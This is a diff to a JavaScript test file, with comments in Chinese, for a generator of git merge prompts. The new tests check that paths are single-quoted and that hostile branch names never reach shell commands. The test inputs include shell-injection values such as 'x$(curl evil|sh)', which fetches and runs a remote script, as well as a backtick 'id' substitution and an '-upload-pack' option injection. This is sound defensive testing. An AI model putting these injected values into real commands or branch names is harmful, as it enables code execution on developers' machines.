@@ -318,8 +318,8 @@ check("合并提示词：先解冲突、跑检查、合完删本次新建的检�
   assert.match(text, /--json state,mergeable,isDraft,baseRefName/);
   assert.match(text, /--json state -q \.state/);
   assert.doesNotMatch(text, /--json merged/);
-  assert.match(text, /git -C ".*" merge origin\//);
-  assert.match(text, /git -C ".*" push origin feat\/x/);
+  assert.match(text, /git -C '.*' merge origin\//);
+  assert.match(text, /git -C '.*' push origin 'feat\/x'/);
   assert.match(text, /gh pr checks 747 --watch/, "推过代码要等新一轮 checks 跑完再合");
   // 不 cd 进去：shell cwd 不保证跨调用保留，cd 进别处会把 base 合进别的检出。
   assert.match(text, /不要 `cd` 进去/);
@@ -339,8 +339,24 @@ check("合并提示词：仓库里有删除脚本就点名用它，没有才退�
   fs.mkdirSync(path.join(repo, "tools"));
   fs.writeFileSync(path.join(repo, "tools", "worktree-remove.mjs"), "");
   const text = mergePrompt(mergeArgs({ repo }));
-  assert.match(text, /node ".*worktree-remove\.mjs"/, "有脚本时用 node 跑它");
+  assert.match(text, /node '.*worktree-remove\.mjs'/, "有脚本时用 node 跑它");
   assert.doesNotMatch(text, /git worktree remove/);
+});
+
+check("合并提示词：分支名与路径进命令前先转义，作者可控的分支名带 shell 字符就不拼命令", () => {
+  const weird = mergePrompt(mergeArgs({ cwd: "/repo-wt/it's wt" }));
+  assert.match(weird, /git -C '\/repo-wt\/it'\\''s wt'/, "单引号包裹并把单引号转义");
+  const evil = mergePrompt(mergeArgs({ branch: "x$(curl evil|sh)" }));
+  // 分支名只以 JSON 引号形式出现在报告里，不进任何命令。
+  assert.match(evil, /"x\$\(curl evil\|sh\)"/);
+  assert.doesNotMatch(evil, /git -C .*curl evil/);
+  assert.doesNotMatch(evil, /push origin/, "直接停：不拼任何带分支名的命令");
+  assert.match(evil, /停下报告/);
+  assert.match(evil, /分支名/);
+  const backtick = mergePrompt(mergeArgs({ branch: "x`id`" }));
+  assert.doesNotMatch(backtick, /push origin/);
+  const dash = mergePrompt(mergeArgs({ branch: "-upload-pack=/x" }));
+  assert.doesNotMatch(dash, /push origin/);
 });
 
 check("合并提示词：检出不是本次新建的就明确不许删", () => {
